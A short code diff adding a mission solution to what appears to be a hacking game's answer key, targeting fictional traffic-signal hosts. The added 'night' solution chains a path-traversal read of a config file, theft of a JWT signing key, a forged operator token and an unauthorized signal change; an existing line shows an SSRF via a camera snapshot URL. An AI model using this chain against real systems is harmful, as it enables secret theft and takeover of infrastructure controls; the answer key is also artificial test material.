@@ -34,6 +34,12 @@ export const solutions: Record<string, (game: Game) => void> = {
   camera: (g) => {
     run(g, 'curl "http://cams.veresk.test/snapshot?url=http://10.20.0.2/set?node=J07%26phase=NS"');
   },
+  night: (g) => {
+    const env = run(g, 'curl "http://night.veresk.test/files?name=....//config/app.env"');
+    g.vars.K = /JWT_KEY=(\S+)/.exec(env)![1];
+    g.vars.T = run(g, `jwt sign '{"alg":"HS256","typ":"JWT"}' '{"role":"operator","district":"*"}' $K`);
+    run(g, `curl -H "Authorization: Bearer $T" -d '{"phase":"EW"}' http://night.veresk.test/signals/J22`);
+  },
 };
 
 export const byId = (id: string) => missions.find((m) => m.id === id)!;
